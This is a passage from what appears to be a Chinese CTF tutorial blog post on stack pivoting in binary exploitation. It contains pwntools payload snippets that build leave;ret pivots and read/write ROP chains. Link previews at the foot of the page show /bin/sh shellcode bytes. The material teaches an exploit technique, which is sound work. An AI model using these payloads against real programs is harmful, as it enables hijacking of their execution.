+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">leave  ; 等价于 mov esp, ebp; pop ebp</span><br></pre></td></tr></table></figure>
+<p><strong>执行流程分析</strong>：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">初始状态：</span><br><span class="line">  saved_ebp = bss - 4  （我们覆盖的值）</span><br><span class="line">  esp 指向 saved_ebp 的位置</span><br><span class="line"></span><br><span class="line">执行 mov esp, ebp：</span><br><span class="line">  esp = bss - 4  （esp 现在指向 bss - 4）</span><br><span class="line"></span><br><span class="line">执行 pop ebp：</span><br><span class="line">  从 esp（bss - 4）位置读取4字节 → ebp</span><br><span class="line">  同时 esp += 4，所以 esp = bss</span><br></pre></td></tr></table></figure>
+<p><strong>巧妙之处</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">
+<p><code>pop ebp</code> 会读取 <code>bss</code> 位置的值（因为 bss - 4 + 4 = bss）</p>
+</li>
+<li class="lvl-5">
+<p>更重要的是，<code>esp</code> 会变成 <code>bss</code>（正好是我们写入 ROP 链的位置）</p>
+</li>
+<li class="lvl-5">
+<p>这样 <code>ret</code> 指令执行时，会从 <code>bss</code> 位置弹出第一个 gadget 地址</p>
+</li>
+</ul>
+<p><strong>为什么不用 bss 直接作为 saved_ebp？</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 如果使用 saved_ebp = bss：</span></span><br><span class="line"><span class="comment"># 执行 mov esp, ebp 后：esp = bss</span></span><br><span class="line"><span class="comment"># 执行 pop ebp 后：ebp = [bss]（读取第一个 gadget 地址），esp = bss + 4</span></span><br><span class="line"><span class="comment"># 这样 esp 指向 bss + 4，跳过了第一个 gadget！</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用 saved_ebp = bss - 4：</span></span><br><span class="line"><span class="comment"># 执行 mov esp, ebp 后：esp = bss - 4</span></span><br><span class="line"><span class="comment"># 执行 pop ebp 后：ebp = [bss]（读取第一个 gadget 地址），esp = bss</span></span><br><span class="line"><span class="comment"># 这样 esp 正好指向 bss，ret 会执行第一个 gadget</span></span><br></pre></td></tr></table></figure>
+<p><strong>实际应用</strong>：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 第一次：写入 ROP 链到 bss</span></span><br><span class="line">payload1 = p32(write_plt) + p32(main_addr) + p32(<span class="number">1</span>) + p32(write_got) + p32(<span class="number">4</span>)</span><br><span class="line"><span class="comment"># 写入到 bss 位置</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 第二次：栈迁移</span></span><br><span class="line">payload2 = <span class="string">b&#x27;A&#x27;</span> * offset + p32(bss - <span class="number">4</span>) + p32(leave_ret)</span><br><span class="line"><span class="comment"># saved_ebp = bss - 4，执行后 esp 指向 bss</span></span><br></pre></td></tr></table></figure>
+<p>这个技巧在32位系统中特别有用，可以精确控制栈指针的位置。</p>
+</li>
+<li class="lvl-3">
+<p><strong>ROP 链的写入方法</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5"><strong>read 函数</strong>：如果程序有 <code>read</code>，可以先调用 <code>read(0, fake_stack, 0x100)</code> 写入</li>
+<li class="lvl-5"><strong>gets 函数</strong>：类似 read，但需要注意换行符</li>
+<li class="lvl-5"><strong>栈溢出 + read</strong>：第一次溢出调用 read 写入 ROP 链，第二次溢出执行栈迁移</li>
+<li class="lvl-5"><strong>格式化字符串</strong>：如果有格式化字符串漏洞，也可以写入</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>两次利用的配合</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 第一次：写入 ROP 链到新栈</span></span><br><span class="line">payload1 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload1 += p64(pop_rdi) + p64(<span class="number">0</span>)           <span class="comment"># read 的第一个参数：stdin</span></span><br><span class="line">payload1 += p64(pop_rsi) + p64(fake_stack)  <span class="comment"># read 的第二个参数：目标地址</span></span><br><span class="line">payload1 += p64(pop_rdx) + p64(<span class="number">0x200</span>)        <span class="comment"># read 的第三个参数：长度</span></span><br><span class="line">payload1 += p64(read_plt)                   <span class="comment"># 调用 read</span></span><br><span class="line">payload1 += p64(main_addr)                   <span class="comment"># 返回 main</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload1)</span><br><span class="line">io.sendline(rop_chain)  <span class="comment"># 发送 ROP 链数据</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 第二次：执行栈迁移</span></span><br><span class="line">payload2 = <span class="string">b&#x27;A&#x27;</span> * offset</span><br><span class="line">payload2 += p64(fake_stack)   <span class="comment"># 覆盖 saved rbp</span></span><br><span class="line">payload2 += p64(leave_ret)   <span class="comment"># 覆盖返回地址</span></span><br><span class="line"></span><br><span class="line">io.sendline(payload2)</span><br></pre></td></tr></table></figure>
+</li>
+<li class="lvl-3">
+<p><strong>栈对齐处理</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">迁移后的栈也需要满足 16 字节对齐</li>
+<li class="lvl-5">如果不对齐，可以在 ROP 链开头添加 <code>ret</code> gadget</li>
+<li class="lvl-5">计算 <code>fake_stack</code> 地址时考虑对齐</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>地址泄露（PIE 情况）</strong></p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 如果目标区域地址不固定，需要先泄露</span></span><br><span class="line"><span class="comment"># 泄露某个函数的地址，计算基地址</span></span><br><span class="line"><span class="comment"># 然后计算 fake_stack 的真实地址</span></span><br><span class="line">base_addr = leaked_addr - offset</span><br><span class="line">fake_stack = base_addr + bss_offset + <span class="number">0x500</span></span><br></pre></td></tr></table></figure>
+</li>
+</ol>
+<h3 id="常见问题-2">常见问题</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>找不到 leave_ret</strong>：尝试查找其他栈迁移 gadget，如 <code>mov rsp, rbp; ret</code> 或 <code>xchg rsp, rax; ret</code></p>
+</li>
+<li class="lvl-2">
+<p><strong>新栈地址不可写</strong>：检查目标区域的权限，选择其他可写区域</p>
+</li>
+<li class="lvl-2">
+<p><strong>ROP 链写入失败</strong>：检查 read/gets 的参数是否正确，确保有写入权限</p>
+</li>
+<li class="lvl-2">
+<p><strong>迁移后程序崩溃</strong>：检查栈对齐，确保 ROP 链构造正确</p>
+</li>
+<li class="lvl-2">
+<p><strong>地址计算错误</strong>：仔细计算偏移量，使用 gdb 动态调试验证地址</p>
+</li>
+</ul>
+<h3 id="与其他技术结合">与其他技术结合</h3>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>ret2libc + stack pivot</strong>：在空间不足时，先迁移栈，再在新栈上构造 ret2libc</p>
+</li>
+<li class="lvl-2">
+<p><strong>ROP + stack pivot</strong>：复杂 ROP 链需要大量空间时使用栈迁移</p>
+</li>
+<li class="lvl-2">
+<p><strong>格式化字符串 + stack pivot</strong>：通过格式化字符串写入 ROP 链，然后栈迁移执行</p>
+</li>
+</ul>
+<link rel="stylesheet" href="/css/spoiler.css" type="text/css"><script src="/js/spoiler.js" type="text/javascript" async></script></article><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/pwn/">pwn</a></div><div class="post-share"><div class="social-share" data-image="/image/sheep.png" data-sites="facebook,twitter,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/01/20/Pwn-ret2shellcode/" title="Pwn ret2shellcode"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">Pwn ret2shellcode</div></div><div class="info-2"><div class="info-item-1">攻击原理 ret2shellcode 的基本概念 ret2shellcode（Return to Shellcode） 是最经典的栈溢出利用技术之一，核心思想是：   将精心构造的 shellcode（机器码）写入到可执行的内存区域   通过栈溢出覆盖返回地址，跳转到 shellcode 的起始地址   程序执行 shellcode，通常用于获取 shell 或执行其他恶意操作   Shellcode 简介 Shellcode 是一段用于实现特定功能的机器码，通常非常精简。最常见的 shellcode 是用于执行 /bin/sh 获取 shell： 12345# 64位 Linux execve(&quot;/bin/sh&quot;, NULL, NULL)shellcode = b&quot;\x48\x31\xf6\x56\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x57\x54\x5f\x6a\x3b\x58\x99\x0f\x05&quot;# 或者使用 pwntools 生成shellcode = asm(shellcraft.s...</div></div></div></a><a class="pagination-related" href="/2026/01/13/Pwn-ret2libc/" title="Pwn ret2libc"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">Pwn ret2libc</div></div><div class="info-2"><div class="info-item-1">攻击原理 ret2libc 的提出背景 当程序开启了 NX（No Execute）保护时，栈被标记为不可执行，无法直接在栈上执行 shellcode。ret2text 技术也失效了，因为程序中没有现成的后门函数。 ret2libc（Return to libc） 技术应运而生，它利用程序已经加载到内存中的 libc 动态链接库中的函数（如 system、execve）来执行命令，从而绕过 NX 保护。 libc 动态链接机制   GOT 表（Global Offset Table）：  存储外部函数（如 puts、printf）的真实地址 在程序运行时由动态链接器填充 每个外部函数在 GOT 表中都有一个条目    PLT 表（Procedure Linkage Table）：  提供外部函数的跳转入口 第一次调用时，通过 PLT 跳转到动态链接器解析函数地址 解析后的地址写入 GOT 表，后续直接跳转    libc 基地址：  libc 库在程序运行时被加载到内存中 由于 ASLR（Address Space Layout Randomization）的存在，每次运行基地址不...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/01/21/Pwn-fmtstr/" title="Pwn fmtstr"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-21</div><div class="info-item-2">Pwn fmtstr</div></div><div class="info-2"><div class="info-item-1">攻击原理 格式化字符串漏洞概述 格式化字符串漏洞（Format String Vulnerability） 是一种常见的漏洞类型，主要出现在使用格式化输出函数（如 printf、sprintf、fprintf 等）时，如果用户输入直接作为格式化字符串参数，攻击者可以通过构造特殊的格式化字符串来实现内存泄露和任意地址写。 漏洞产生原因 正常情况下，格式化函数应该这样使用： 1printf(&quot;%s&quot;, user_input);  // 正确：格式化字符串和参数分离 但存在漏洞的代码可能是： 123printf(user_input);  // 错误：用户输入直接作为格式化字符串// 或printf(user_input, arg1, arg2);  // 错误：用户输入作为格式化字符串 当用户输入包含格式化字符（如 %x、%p、%s、%n）时，程序会按照格式化字符串的规则解析参数，导致安全问题。 格式化字符串的栈布局 当调用 printf(format, arg1, arg2, ...) 时，参数在栈上的布局如下（32位系统）： 12345678910111213...</div></div></div></a><a class="pagination-related" href="/2026/01/20/Pwn-rop/" title="Pwn rop"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-20</div><div class="info-item-2">Pwn rop</div></div><div class="info-2"><div class="info-item-1">攻击原理 ROP 技术概述 ROP（Return-Oriented Programming，面向返回的编程） 是一种高级的代码复用攻击技术，由 ret2libc 技术发展而来。当程序开启了 NX（栈不可执行）保护时，无法在栈上执行 shellcode，ROP 技术通过利用程序中已有的代码片段（gadget）来构造攻击链。 ROP 的核心思想 ROP 的核心思想是利用程序中的现有代码片段，通过精心构造的返回地址链，让程序按照攻击者的意图执行一系列操作，最终实现攻击目标。 Gadget 的概念 Gadget 是 ROP 的基本单元，是一段以 ret 指令结尾的短代码序列。每个 gadget 完成一个简单的操作，多个 gadget 组合起来可以完成复杂的功能。 常见的 gadget 类型：   寄存器操作：pop rax; ret、pop rdi; ret、mov rax, rdi; ret   内存操作：mov [rax], rdi; ret、pop rax; pop rdi; mov [rax], rdi; ret   算术运算：add rax, rdi; ret、sub rax,...</div></div></div></a><a class="pagination-related" href="/2026/01/20/Pwn-ret2shellcode/" title="Pwn ret2shellcode"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-20</div><div class="info-item-2">Pwn ret2shellcode</div></div><div class="info-2"><div class="info-item-1">攻击原理 ret2shellcode 的基本概念 ret2shellcode（Return to Shellcode） 是最经典的栈溢出利用技术之一，核心思想是：   将精心构造的 shellcode（机器码）写入到可执行的内存区域   通过栈溢出覆盖返回地址，跳转到 shellcode 的起始地址   程序执行 shellcode，通常用于获取 shell 或执行其他恶意操作   Shellcode 简介 Shellcode 是一段用于实现特定功能的机器码，通常非常精简。最常见的 shellcode 是用于执行 /bin/sh 获取 shell： 12345# 64位 Linux execve(&quot;/bin/sh&quot;, NULL, NULL)shellcode = b&quot;\x48\x31\xf6\x56\x48\xbf\x2f\x62\x69\x6e\x2f\x2f\x73\x68\x57\x54\x5f\x6a\x3b\x58\x99\x0f\x05&quot;# 或者使用 pwntools 生成shellcode = asm(shellcraft.s...</div></div></div></a><a class="pagination-related" href="/2026/01/13/Pwn-ret2libc/" title="Pwn ret2libc"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-01-13</div><div class="info-item-2">Pwn ret2libc</div></div><div class="info-2"><div class="info-item-1">攻击原理 ret2libc 的提出背景 当程序开启了 NX（No Execute）保护时，栈被标记为不可执行，无法直接在栈上执行 shellcode。ret2text 技术也失效了，因为程序中没有现成的后门函数。 ret2libc（Return to libc） 技术应运而生，它利用程序已经加载到内存中的 libc 动态链接库中的函数（如 system、execve）来执行命令，从而绕过 NX 保护。 libc 动态链接机制   GOT 表（Global Offset Table）：  存储外部函数（如 puts、printf）的真实地址 在程序运行时由动态链接器填充 每个外部函数在 GOT 表中都有一个条目    PLT 表（Procedure Linkage Table）：  提供外部函数的跳转入口 第一次调用时，通过 PLT 跳转到动态链接器解析函数地址 解析后的地址写入 GOT 表，后续直接跳转    libc 基地址：  libc 库在程序运行时被加载到内存中 由于 ASLR（Address Space Layout Randomization）的存在，每次运行基地址不...</div></div></div></a><a class="pagination-related" href="/2025/12/27/Pwn-ret2text/" title="Pwn ret2text"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-27</div><div class="info-item-2">Pwn ret2text</div></div><div class="info-2"><div class="info-item-1">攻击原理 栈的基本结构 在程序执行过程中，每个函数调用都会在栈上分配一段内存空间，称为栈帧（Stack Frame）。栈帧的结构如下（以64位系统为例）： 1234567891011高地址+------------------+|   参数区域        |  (函数参数，64位前6个参数通过寄存器传递)+------------------+|   返回地址        |  (saved rip, 8字节) ← 关键：控制流劫持的目标+------------------+|   保存的rbp       |  (saved rbp, 8字节)+------------------+|   局部变量        |  (缓冲区、局部变量等)+------------------+低地址 函数调用与返回机制 当函数被调用时：   call 指令：将下一条指令的地址（返回地址）压入栈中   函数序言（prologue）： 123push rbp        ; 保存旧的rbpmov rbp, rsp    ; 设置新的栈帧基址sub rsp, 0x30   ; 为局部变...</div></div></div></a><a class="pagination-related" href="/2025/12/27/Pwn-Tools/" title="Pwn Tools"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2025-12-27</div><div class="info-item-2">Pwn Tools</div></div><div class="info-2"><div class="info-item-1">pwntools pwntools 是 CTF Pwn 题最常用的 Python 库，提供了与二进制程序交互、调试、ROP 链构造等功能。 模板 123456789101112131415from pwn import *import syscontext.terminal = [&#x27;tmux&#x27;, &#x27;sp&#x27;, &#x27;-h&#x27;]context.update(log_level=&#x27;debug&#x27;, os=&#x27;linux&#x27;, arch=&#x27;amd64&#x27;)if len(sys.argv) &gt; 1 and sys.argv[1] == &quot;r&quot;:    io = remote(&#x27;&#x27;)else:    io = process(&#x27;&#x27;)elf = ELF(&#x27;&#x27;)# exploitio.interactive() 常用函数 1234567891011121314151617181920212223242526...</div></div></div></a></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/image/sheep.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Huayi</div><div class="author-info-description">Time to Code.</div><div class="site-data"><a href="/archives/"><div class="headline">文章</div><div class="length-num">101</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">40</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">18</div></a></div><a id="card-info-btn" target="_blank" rel="noopener" href="https://github.com/huaeryi"><i class="fab fa-github"></i><span>Follow Me</span></a></div><div class="card-widget card-announcement"><div class="item-headline"><i class="fas fa-bullhorn fa-shake"></i><span>公告</span></div><div class="announcement_content">🚧施工中...</div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E5%8E%9F%E7%90%86-3"><span class="toc-number">1.</span> <span class="toc-text">攻击原理</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Stack-Pivot-%E7%9A%84%E6%8F%90%E5%87%BA%E8%83%8C%E6%99%AF"><span class="toc-number">1.1.</span> <span class="toc-text">Stack Pivot 的提出背景</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A0%88%E8%BF%81%E7%A7%BB%E7%9A%84%E6%A0%B8%E5%BF%83%E5%8E%9F%E7%90%86"><span class="toc-number">1.2.</span> <span class="toc-text">栈迁移的核心原理</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%A0%88%E8%BF%81%E7%A7%BB%E7%9A%84%E6%94%BB%E5%87%BB%E6%B5%81%E7%A8%8B"><span class="toc-number">1.3.</span> <span class="toc-text">栈迁移的攻击流程</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%B8%80%E9%98%B6%E6%AE%B5%EF%BC%9A%E5%87%86%E5%A4%87%E6%96%B0%E7%9A%84%E6%A0%88%E7%A9%BA%E9%97%B4"><span class="toc-number">1.3.1.</span> <span class="toc-text">第一阶段：准备新的栈空间</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E7%AC%AC%E4%BA%8C%E9%98%B6%E6%AE%B5%EF%BC%9A%E6%89%A7%E8%A1%8C%E6%A0%88%E8%BF%81%E7%A7%BB"><span class="toc-number">1.3.2.</span> <span class="toc-text">第二阶段：执行栈迁移</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E7%A4%BA%E6%84%8F%E5%9B%BE-2"><span class="toc-number">1.4.</span> <span class="toc-text">攻击示意图</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%85%B3%E9%94%AE%E8%A6%81%E7%82%B9-3"><span class="toc-number">1.5.</span> <span class="toc-text">关键要点</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E4%BE%8B%E9%A2%98-3"><span class="toc-number">2.</span> <span class="toc-text">例题</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Black-Watch-%E5%85%A5%E7%BE%A4%E9%A2%98-PWN"><span class="toc-number">2.1.</span> <span class="toc-text">[Black Watch 入群题]PWN</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%80%9D%E8%B7%AF%E6%80%BB%E7%BB%93-3"><span class="toc-number">3.</span> <span class="toc-text">思路总结</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E6%94%BB%E5%87%BB%E6%AD%A5%E9%AA%A4-3"><span class="toc-number">3.1.</span> <span class="toc-text">攻击步骤</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%85%B3%E9%94%AE%E6%8A%80%E5%B7%A7-2"><span class="toc-number">3.2.</span> <span class="toc-text">关键技巧</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%B8%B8%E8%A7%81%E9%97%AE%E9%A2%98-2"><span class="toc-number">3.3.</span> <span class="toc-text">常见问题</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%8E%E5%85%B6%E4%BB%96%E6%8A%80%E6%9C%AF%E7%BB%93%E5%90%88"><span class="toc-number">3.4.</span> <span class="toc-text">与其他技术结合</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/26/Rev-Python/" title="Rev Python">Rev Python</a><time datetime="2026-01-26T03:46:06.000Z" title="发表于 2026-01-26 11:46:06">2026-01-26</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/21/Pwn-fmtstr/" title="Pwn fmtstr">Pwn fmtstr</a><time datetime="2026-01-21T03:58:09.000Z" title="发表于 2026-01-21 11:58:09">2026-01-21</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/20/Pwn-rop/" title="Pwn rop">Pwn rop</a><time datetime="2026-01-20T07:14:36.000Z" title="发表于 2026-01-20 15:14:36">2026-01-20</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/20/Pwn-ret2shellcode/" title="Pwn ret2shellcode">Pwn ret2shellcode</a><time datetime="2026-01-20T03:36:48.000Z" title="发表于 2026-01-20 11:36:48">2026-01-20</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/2026/01/13/Pwn-stack-pivot/" title="Pwn stack pivot">Pwn stack pivot</a><time datetime="2026-01-13T08:05:17.000Z" title="发表于 2026-01-13 16:05:17">2026-01-13</time></div></div></div></div></div></div></main><footer id="footer"><div class="footer-other"><div class="footer-copyright"><span class="copyright">&copy;&nbsp;2022 - 2026 By Huayi</span><span class="framework-info"><span>框架 </span><a target="_blank" rel="noopener" href="https://hexo.io">Hexo 6.1.0</a><span class="footer-separator">|</span><span>主题 </span><a target="_blank" rel="noopener" href="https://github.com/jerryc127/hexo-theme-butterfly">Butterfly 5.4.3</a></span></div></div></footer></div><div id="rightside"><div id="rightside-config-hide"><button id="readmode" type="button" title="阅读模式"><i class="fas fa-book-open"></i></button><button id="darkmode" type="button" title="日间和夜间模式切换"><i class="fas fa-adjust"></i></button><button id="hide-aside-btn" type="button" title="单栏和双栏切换"><i class="fas fa-arrows-alt-h"></i></button></div><div id="rightside-config-show"><button id="rightside-config" type="button" title="设置"><i class="fas fa-cog fa-spin"></i></button><button class="close" id="mobile-toc-button" type="button" title="目录"><i class="fas fa-list-ul"></i></button><button id="go-up" type="button" title="回到顶部"><span class="scroll-percent"></span><i class="fas fa-arrow-up"></i></button></div></div><div><script src="/js/utils.js"></script><script src="/js/main.js"></script><div class="js-pjax"><script>(() => {
+  const loadMathjax = () => {
+    if (!window.MathJax) {
+      window.MathJax = {
+        tex: {
+          inlineMath: [['$', '$'], ['\\(', '\\)']],
+          tags: 'none',
+        },
+        chtml: {
+          scale: 1.1
+        },
+        options: {
+          enableMenu: true,
+          renderActions: {
+            findScript: [10, doc => {
+              for (const node of document.querySelectorAll('script[type^="math/tex"]')) {
+                const display = !!node.type.match(/; *mode=display/)
+                const math = new doc.options.MathItem(node.textContent, doc.inputJax[0], display)
+                const text = document.createTextNode('')
+                node.parentNode.replaceChild(text, node)
+                math.start = {node: text, delim: '', n: 0}
+                math.end = {node: text, delim: '', n: 0}
+                doc.math.push(math)
+              }
+            }, '']
+          }
+        }
+      }
+
+      const script = document.createElement('script')
+      script.src = 'https://cdn.jsdelivr.net/npm/mathjax/es5/tex-mml-chtml.min.js'
+      script.id = 'MathJax-script'
+      script.async = true
+      document.head.appendChild(script)
+    } else {
+      MathJax.startup.document.state(0)
+      MathJax.texReset()
+      MathJax.typesetPromise()
+    }
+  }
+
+  btf.addGlobalFn('encrypt', loadMathjax, 'mathjax')
+  window.pjax ? loadMathjax() : window.addEventListener('load', loadMathjax)
+})()</script></div><script async data-pjax src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script><div id="local-search"><div class="search-dialog"><nav class="search-nav"><span class="search-dialog-title">搜索</span><span id="loading-status"></span><button class="search-close-button"><i class="fas fa-times"></i></button></nav><div class="text-center" id="loading-database"><i class="fas fa-spinner fa-pulse"></i><span>  数据加载中</span></div><div class="search-wrap"><div id="local-search-input"><div class="local-search-box"><input class="local-search-box--input" placeholder="搜索文章" type="text"/></div></div><hr/><div id="local-search-results"></div><div id="local-search-stats-wrap"></div></div></div><div id="search-mask"></div><script src="/js/search/local-search.js"></script></div></div></body></html>
